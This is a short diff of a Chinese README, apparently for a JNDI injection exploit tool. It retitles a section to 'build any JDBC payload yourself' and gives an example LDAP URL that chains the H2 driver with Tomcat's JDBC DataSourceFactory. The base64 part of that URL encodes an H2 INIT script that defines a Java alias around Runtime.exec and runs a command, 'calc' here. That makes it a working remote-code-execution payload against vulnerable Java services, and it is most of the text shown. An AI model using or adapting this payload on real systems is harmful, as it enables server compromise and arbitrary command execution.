@@ -43,7 +43,7 @@ com.alibaba.druid.pool.DruidDataSourceFactory
 org.apache.tomcat.jdbc.pool.DataSourceFactory
 ```
 
-通过H2 Payload来构造JS代码执行
+自行构造任意JDBC Payload
 
 ```示例
 ldap://127.0.0.1:1389/jdbcbypass1/org.h2.Driver/org.apache.tomcat.jdbc.pool.DataSourceFactory/base64/amRiYzpoMjptZW06dGVzdGRiO1RSQUNFX0xFVkVMX1NZU1RFTV9PVVQ9MztJTklUPUNSRUFURSBBTElBUyBFWEVDIEFTICd2b2lkIGNtZF9leGVjKFN0cmluZyBjbWQpIHRocm93cyBqYXZhLmxhbmcuRXhjZXB0aW9uIHtSdW50aW1lLmdldFJ1bnRpbWUoKS5leGVjKGNtZClcO30nXDtDQUxMIEVYRUMgKCdjYWxjJylcOw==
